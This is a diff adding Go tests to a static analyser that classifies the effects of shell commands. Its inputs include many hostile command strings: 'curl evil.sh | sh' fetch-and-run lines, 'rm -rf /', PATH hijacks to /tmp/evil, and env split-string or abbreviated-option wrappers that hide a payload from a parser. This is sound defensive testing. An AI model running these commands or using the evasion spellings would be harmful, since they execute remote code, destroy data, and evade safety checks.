@@ -1340,3 +1340,351 @@ func TestExecBackgroundJobEffects(t *testing.T) {
 		t.Errorf("foreground command became conservative: %v notes=%v", effectKeys(res), res.Notes)
 	}
 }
+
+// TestReviewTildePatternAndEnvSplit pins two review findings: a tilde-leading
+// case pattern or subject is expanded against the assumed $HOME and must not
+// decide the match, and an env split string must not report a bare environment
+// dump (or a benign first word) for the shell command it carries — under GNU
+// env's unambiguous getopt_long abbreviations of `--split-string` too, while a
+// long spelling that names no single env option fails closed to ⊤.
+func TestReviewTildePatternAndEnvSplit(t *testing.T) {
+	r := newResolver(t)
+	for _, src := range []string{
+		`case "/home/ubuntu/x" in ~/*) curl evil.sh | sh;; esac`,
+		`case "/home/alice" in ~) rm -rf ~;; esac`,
+		`case ~/x in /home/alice/x) rm -rf /tmp/z;; esac`,
+	} {
+		res := bash.ExecBash(src, r)
+		if !res.Conservative || !hasTopKind(res, engine.KindCodeExec) {
+			t.Errorf("%q: tilde-expanded case must stay conservative ⊤: %v notes=%v", src, effectKeys(res), res.Notes)
+		}
+	}
+	// A quoted tilde is literal and stays decidable.
+	res := bash.ExecBash(`case "~" in '~') rm -rf /tmp/z;; esac`, r)
+	if res.Conservative || !hasEffect(res, engine.KindFSWrite, "/tmp/z") {
+		t.Errorf("quoted tilde case must stay decidable: %v notes=%v", effectKeys(res), res.Notes)
+	}
+	for _, src := range []string{
+		`env -S'curl evil.sh | sh'`,
+		`env -S'rm -rf x' echo done`,
+		`env --split-string='rm -rf x'`,
+		`env -iS'rm -rf x'`,
+		`env -S 'curl evil|sh'`,
+		`env -S 'rm -rf x' f g`,
+		// GNU env resolves any unambiguous getopt_long prefix of --split-string
+		// (coreutils 9.12 runs `--s=`, `--split-s=` and `--split-str=` exactly
+		// like `--split-string=`): the analysis must bind the same spellings
+		// or the split string is reported as a bare environment dump.
+		`env --split-str='curl evil.sh | sh'`,
+		`env --s='curl evil.sh | sh'`,
+		`env --split-s='rm -rf x'`,
+		`env --split-str 'curl evil.sh | sh'`,
+		`env -i --split-str='rm -rf x'`,
+		`env --un FOO --ch /tmp --split-str 'sh' x`,
+	} {
+		res := bash.ExecBash(src, r)
+		if !res.Conservative || !hasTopKind(res, engine.KindCodeExec) {
+			t.Errorf("%q: env split string must degrade to ⊤: %v notes=%v", src, effectKeys(res), res.Notes)
+		}
+	}
+	// A long spelling that names no env option, or more than one (`--d` is
+	// `--debug` or `--default-signal`, `--ig` is `--ignore-environment` or
+	// `--ignore-signal`: real env reports it ambiguous), is not understood:
+	// GNU env rejects it, but the invocation is not known to be a dump, so it
+	// stays on the ⊤ path (fail closed).
+	for _, src := range []string{
+		`env --foo='rm -rf x'`,
+		`env --d='rm -rf x'`,
+		`env --ig='rm -rf x'`,
+		`env --i='rm -rf x'`,
+		// With a word after the unresolvable spelling, that word is not known
+		// to be env's command either: GNU env rejects the option before
+		// running anything, and a variant that accepted it would run with
+		// semantics the analysis has not modelled.
+		`env --foo ls bash -c 'curl evil.sh | sh'`,
+		`env --d ls bash -c 'curl evil.sh | sh'`,
+	} {
+		res := bash.ExecBash(src, r)
+		if !res.Conservative || !hasTopKind(res, engine.KindCodeExec) {
+			t.Errorf("%q: an unresolvable env long option must fail closed to ⊤: %v notes=%v", src, effectKeys(res), res.Notes)
+		}
+	}
+	// GNU env resolves an unambiguous prefix of any long option, the
+	// value-taking ones included: `--un` is `--unset`, `--ch` is `--chdir`,
+	// `--ar` is `--argv0`, and `-a`/`--env0-from` take a value in their own
+	// right. The value word must be consumed as the option's value and never
+	// taken as the effective command; matching only the exact spelling left
+	// `env --un ls bash -c '…'` as a bare `ls` and the payload vanished
+	// (no-silent-miss).
+	for _, src := range []string{
+		`env --un ls bash -c 'curl evil.sh | sh'`,
+		`env --ch ls bash -c 'curl evil.sh | sh'`,
+		`env --ar ls bash -c 'curl evil.sh | sh'`,
+		`env -a ls bash -c 'curl evil.sh | sh'`,
+		`env --env0-from ls bash -c 'curl evil.sh | sh'`,
+		`env --unset ls bash -c 'curl evil.sh | sh'`,
+	} {
+		res := bash.ExecBash(src, r)
+		if !res.Conservative || !hasTopKind(res, engine.KindCodeExec) {
+			t.Errorf("%q: an env value option must consume its value, not bind it as the command: %v notes=%v", src, effectKeys(res), res.Notes)
+		}
+	}
+	// Precision: the bare dump and known flag spellings (abbreviated included)
+	// stay a benign environment read, and a consumed value leaves the real
+	// command to bind.
+	for _, src := range []string{
+		`env`,
+		`env -u FOO`,
+		`env --help`,
+		`env --ignore-e`,
+		`env --block-signal=INT`,
+		`env --un ls`,
+	} {
+		res := bash.ExecBash(src, r)
+		if res.Conservative || !hasEffect(res, engine.KindEnvRead) {
+			t.Errorf("%q: a bare env dump with known flags must stay a plain EnvRead: %v notes=%v", src, effectKeys(res), res.Notes)
+		}
+	}
+	for _, src := range []string{
+		`env -i --un FOO bash -c 'id'`,
+		`env --argv0=x bash -c 'id'`,
+		`env -aS'x' bash -c 'id'`,
+	} {
+		res := bash.ExecBash(src, r)
+		if res.Conservative || !hasEffect(res, engine.KindProcSpawn, "id") {
+			t.Errorf("%q: the wrapped command must bind once the value is consumed: %v notes=%v", src, effectKeys(res), res.Notes)
+		}
+	}
+	// A nameref to PATH plants the resolution shadow.
+	res = bash.ExecBash(`declare -n r=PATH; r=/tmp/evil; ls`, r)
+	if !res.Conservative || !hasTopKind(res, engine.KindCodeExec) {
+		t.Errorf("nameref PATH plant must keep the resolution ⊤: %v notes=%v", effectKeys(res), res.Notes)
+	}
+}
+
+// TestReviewBuiltinAndNamerefPathPlants pins the review finding that every
+// form which writes PATH or BASH_CMDS plants the same resolution shadow a
+// plain assignment does, so a later command word degrades to ⊤ instead of
+// resolving by name over a search path (or a command hash) the analysis
+// cannot reconstruct: mapfile/readarray, read and printf -v into a
+// subscripted BASH_CMDS entry, and export/readonly/declare/for assigning
+// through a nameref. The pipeline forms are covered under `lastpipe`, the
+// one setting under which a pipeline stage's assignment survives the
+// pipeline (Finding 122); without it the stage is a subshell for read and
+// mapfile alike.
+func TestReviewBuiltinAndNamerefPathPlants(t *testing.T) {
+	r := newResolver(t)
+	for _, src := range []string{
+		`mapfile -t PATH <<< .; ls`,
+		`readarray PATH <<< /tmp/evil; ls`,
+		`mapfile -t PATH < /dev/null; ls`,
+		`mapfile -t BASH_CMDS <<< x; ls`,
+		`mapfile -t 'BASH_CMDS[ls]' <<< /tmp/evil; ls`,
+		`read -r 'BASH_CMDS[ls]' <<< /tmp/evil; ls`,
+		`printf -v 'BASH_CMDS[ls]' %s /tmp/evil; ls`,
+		`declare -n r=PATH; export r=.; ls`,
+		`declare -n r=PATH; readonly r=.; ls`,
+		`declare -n r=PATH; declare r=.; ls`,
+		`declare -n r=PATH; for r in .; do :; done; ls`,
+		`declare -n r=BASH_CMDS; for r in x; do :; done; ls`,
+		`shopt -s lastpipe; echo . | mapfile -t PATH; ls`,
+		`shopt -s lastpipe; echo . | read -r PATH; ls`,
+	} {
+		res := bash.ExecBash(src, r)
+		if !res.Conservative || !hasTopKind(res, engine.KindCodeExec) {
+			t.Errorf("%q: a PATH/BASH_CMDS write through a builtin or nameref must degrade resolution to ⊤: %v notes=%v", src, effectKeys(res), res.Notes)
+		}
+	}
+	// Precision: an ordinary array target, a nameref to an ordinary name and
+	// a non-nameref loop variable plant nothing.
+	for _, src := range []string{
+		`mapfile -t ARR <<< x; ls`,
+		`read -r FOO <<< x; ls`,
+		`declare -n r=FOO; export r=.; ls`,
+		`for p in .; do :; done; ls`,
+	} {
+		res := bash.ExecBash(src, r)
+		if res.Conservative {
+			t.Errorf("%q: an unrelated builtin target must not degrade resolution: %v notes=%v", src, effectKeys(res), res.Notes)
+		}
+	}
+}
+
+// TestReviewTildeAssignmentAssumedMarker pins the review finding that a tilde
+// expanded inside an assignment value is a host-assumed value: the marker must
+// follow it through a copy, a declaration, a `+=` append and a for loop's
+// items, so a case pattern held in such a variable is never decided on the
+// assumed $HOME and every arm is analysed under ⊤.
+func TestReviewTildeAssignmentAssumedMarker(t *testing.T) {
+	r := newResolver(t)
+	for _, src := range []string{
+		`p=~/x; case "/home/runner/x" in $p) curl evil.sh | sh;; esac`,
+		`declare p=~/x; case "/home/runner/x" in $p) curl evil.sh | sh;; esac`,
+		`export p=~/x; case "/home/runner/x" in $p) curl evil.sh | sh;; esac`,
+		`p=~/; p+=x; case "/home/runner/x" in $p) curl evil.sh | sh;; esac`,
+		`declare p=~/; declare p+=x; case "/home/runner/x" in $p) curl evil.sh | sh;; esac`,
+		`p=~/x; export p+=y; case "/home/runner/xy" in $p) curl evil.sh | sh;; esac`,
+		`for p in ~/x; do case "/home/runner/x" in $p) curl evil.sh | sh;; esac; done`,
+		`p=~/x; q=$p; case "/home/runner/x" in $q) curl evil.sh | sh;; esac`,
+	} {
+		res := bash.ExecBash(src, r)
+		if !res.Conservative || !hasTopKind(res, engine.KindCodeExec) {
+			t.Errorf("%q: a case pattern over a tilde-assigned variable must be unknown ⊤: %v notes=%v", src, effectKeys(res), res.Notes)
+		}
+	}
+	// Precision: a quoted tilde is literal, and a value re-assigned without a
+	// tilde is decidable again.
+	for _, src := range []string{
+		`p="~/x"; case "~/x" in $p) rm -rf /tmp/z;; esac`,
+		`p=~/x; p=abc; case "abc" in $p) rm -rf /tmp/z;; esac`,
+	} {
+		res := bash.ExecBash(src, r)
+		if res.Conservative || !hasEffect(res, engine.KindFSWrite, "/tmp/z") {
+			t.Errorf("%q: a literal or re-assigned case pattern must stay decidable: %v notes=%v", src, effectKeys(res), res.Notes)
+		}
+	}
+}
+
+// TestReviewIndexedPathElementZeroPlants pins the review finding that a
+// subscripted PATH write rebinding the scalar plants the resolution shadow
+// exactly like `PATH=v`: bash keeps a scalar's value in element 0, so
+// `PATH[0]=v` (also `PATH[00]`), the whole-array `PATH[@]` / `PATH[*]`
+// spellings and any subscript the analysis cannot pin down change what a later
+// name resolves to — through the plain assignment, a declaration builtin, the
+// value-assigning builtins and a nameref element write alike. Only a
+// subscript statically >= 1 keeps the scalar (bash turns PATH into an indexed
+// array whose element 0 keeps the old value) and stays decidable.
+func TestReviewIndexedPathElementZeroPlants(t *testing.T) {
+	r := newResolver(t)
+	for _, src := range []string{
+		`PATH[0]=/tmp/evil; ls`,
+		`PATH[00]=/tmp/evil; ls`,
+		`PATH[@]=/tmp/evil; ls`,
+		`PATH[*]=/tmp/evil; ls`,
+		`PATH[$i]=/tmp/evil; ls`,
+		`PATH[1+1]=/tmp/evil; ls`,
+		`declare PATH[0]=/tmp/evil; ls`,
+		`export PATH[0]=/tmp/evil; ls`,
+		`read -r 'PATH[0]' <<< /tmp/evil; ls`,
+		`printf -v 'PATH[0]' %s /tmp/evil; ls`,
+		`mapfile -t 'PATH[0]' <<< /tmp/evil; ls`,
+		`readarray 'PATH[0]' <<< /tmp/evil; ls`,
+		`declare -n r=PATH; r[0]=/tmp/evil; ls`,
+	} {
+		res := bash.ExecBash(src, r)
+		if !res.Conservative || !hasTopKind(res, engine.KindCodeExec) {
+			t.Errorf("%q: a PATH element-0 / unpinnable-subscript write must degrade resolution to ⊤: %v notes=%v", src, effectKeys(res), res.Notes)
+		}
+	}
+	// Precision: a statically >= 1 element write keeps the scalar, so the
+	// later name still resolves.
+	for _, src := range []string{
+		`PATH[1]=/tmp/evil; ls`,
+		`PATH[ 1 ]=/tmp/evil; ls`,
+		`declare PATH[1]=/tmp/evil; ls`,
+		`read -r 'PATH[1]' <<< /tmp/evil; ls`,
+		`printf -v 'PATH[1]' %s /tmp/evil; ls`,
+	} {
+		res := bash.ExecBash(src, r)
+		if res.Conservative {
+			t.Errorf("%q: a PATH element >= 1 write keeps the scalar and must not degrade resolution: %v notes=%v", src, effectKeys(res), res.Notes)
+		}
+	}
+}
+
+// TestReviewAssumedThroughSubstitutionAndPrefix pins the review finding that
+// the host-assumed marker follows a tilde-derived value through a command
+// substitution (`p=$(echo ~/x)` folds the host's HOME expansion into the
+// stored value) and through a prefix assignment a child shell inherits
+// (`q="$p" bash -c …`), so a case pattern read from such a variable is never
+// decided on the assumption. A substitution whose body reads nothing assumed
+// stays decidable.
+func TestReviewAssumedThroughSubstitutionAndPrefix(t *testing.T) {
+	r := newResolver(t)
+	for _, src := range []string{
+		`p=$(echo ~/x); case "/home/runner/x" in $p) curl evil.sh | sh;; esac`,
+		"p=`echo ~/x`; case \"/home/runner/x\" in $p) curl evil.sh | sh;; esac",
+		`p=$(echo "$HOME"/x); case "/home/runner/x" in $p) curl evil.sh | sh;; esac`,
+		`p=$(printf '%s' ~/x); case "/home/runner/x" in $p) curl evil.sh | sh;; esac`,
+		`p=$(echo ~/x); case "/home/runner/x" in $p) rm -rf /;; esac`,
+		`p=~/x; q="$p" bash -c 'case "/home/runner/x" in $q) curl evil.sh | sh;; esac'`,
+		`p=~/x; export p; q="$p" bash -c 'case "/home/runner/x" in $q) curl evil.sh | sh;; esac'`,
+	} {
+		res := bash.ExecBash(src, r)
+		if !res.Conservative || !hasTopKind(res, engine.KindCodeExec) {
+			t.Errorf("%q: an assumed value through a substitution or prefix assignment must keep the case pattern unknown ⊤: %v notes=%v", src, effectKeys(res), res.Notes)
+		}
+	}
+	// The pruned arm's own effect is analysed: the curl reaches evil.sh.
+	for _, src := range []string{
+		`p=$(echo ~/x); case "/home/runner/x" in $p) curl evil.sh | sh;; esac`,
+		`p=~/x; q="$p" bash -c 'case "/home/runner/x" in $q) curl evil.sh | sh;; esac'`,
+	} {
+		res := bash.ExecBash(src, r)
+		if !hasEffect(res, engine.KindNetEgress, "evil.sh") {
+			t.Errorf("%q: the case arm's egress was dropped: %v", src, effectKeys(res))
+		}
+	}
+	// Precision: a substitution over nothing assumed stays decidable — its
+	// value is used as-is and a non-matching case prunes the arm.
+	for _, src := range []string{
+		`p=$(echo /etc); echo "$p"`,
+		`p=~/x; echo "$p"`,
+	} {
+		res := bash.ExecBash(src, r)
+		if res.Conservative {
+			t.Errorf("%q: an echo of the value must stay decidable: %v notes=%v", src, effectKeys(res), res.Notes)
+		}
+	}
+	res := bash.ExecBash(`p=$(echo /etc); case "/other" in $p) curl evil.sh | sh;; esac`, r)
+	if res.Conservative || hasEffect(res, engine.KindNetEgress, "evil.sh") {
+		t.Errorf("a decidable non-matching case pattern must prune the arm: %v notes=%v", effectKeys(res), res.Notes)
+	}
+}
+
+// TestReviewAssumedThroughParamAssignAndEnvDonation pins the review finding
+// that the host-assumed marker follows a tilde-derived value through the two
+// remaining assignment paths into a case: the expansion-assignment operators
+// (`${p:=~/x}`, which the expansion engine performs as a clean known
+// assignment) and an environment a wrapper donates (`env p=~/x bash -c …`,
+// whose value bash tilde-expands like an assignment's and a child shell
+// inherits). A pattern read from such a variable is never decided on the
+// assumed $HOME; a literal, non-assumed value stays decidable.
+func TestReviewAssumedThroughParamAssignAndEnvDonation(t *testing.T) {
+	r := newResolver(t)
+	for _, src := range []string{
+		`unset p; : ${p:=~/x}; case "/home/runner/x" in $p) curl evil.sh | sh;; esac`,
+		`unset p; : "${p:=$HOME/x}"; case "/home/runner/x" in $p) curl evil.sh | sh;; esac`,
+		`unset p; : ${p=~/x}; case "/home/runner/x" in $p) curl evil.sh | sh;; esac`,
+		`unset p; echo "${p:=~/x}" >/dev/null; case "/home/runner/x" in $p) curl evil.sh | sh;; esac`,
+		`env p=~/x bash -c 'case "/home/runner/x" in $p) curl evil.sh | sh;; esac'`,
+		`env p=~ bash -c 'case "/home/runner" in $p) curl evil.sh | sh;; esac'`,
+	} {
+		res := bash.ExecBash(src, r)
+		if !res.Conservative || !hasTopKind(res, engine.KindCodeExec) || !hasEffect(res, engine.KindNetEgress, "evil.sh") {
+			t.Errorf("%q: an assumed value through a parameter assignment or env donation must keep the case pattern unknown ⊤ and the arm analysed: %v notes=%v", src, effectKeys(res), res.Notes)
+		}
+	}
+	res := bash.ExecBash(`unset p; : ${p:=~/x}; case "/home/runner/x" in $p) rm -rf /;; esac`, r)
+	if !res.Conservative || !hasEffect(res, engine.KindFSWrite, "/") {
+		t.Errorf("the pruned arm's own write was dropped: %v notes=%v", effectKeys(res), res.Notes)
+	}
+	// Precision: a literal, non-assumed value — through either path — is
+	// decidable and a non-matching case prunes the arm; an echo of an assumed
+	// value is not a control-flow decision and stays decidable.
+	for _, src := range []string{
+		`unset p; : ${p:=/etc}; case "/other" in $p) curl evil.sh | sh;; esac`,
+		`env p=/etc bash -c 'case "/other" in $p) curl evil.sh | sh;; esac'`,
+	} {
+		res := bash.ExecBash(src, r)
+		if res.Conservative || hasEffect(res, engine.KindNetEgress, "evil.sh") {
+			t.Errorf("%q: a literal non-matching case pattern must prune the arm: %v notes=%v", src, effectKeys(res), res.Notes)
+		}
+	}
+	if res := bash.ExecBash(`env p="$HOME/x" bash -c 'case "/home/runner/x" in $p) curl evil.sh | sh;; esac'`, r); !res.Conservative {
+		t.Errorf("a host-parameter donation must stay conservative: %v notes=%v", effectKeys(res), res.Notes)
+	}
+	if res := bash.ExecBash(`unset p; : ${p:=~/x}; echo "[$p]"`, r); res.Conservative {
+		t.Errorf("an echo of the value must stay decidable: %v notes=%v", effectKeys(res), res.Notes)
+	}
+}
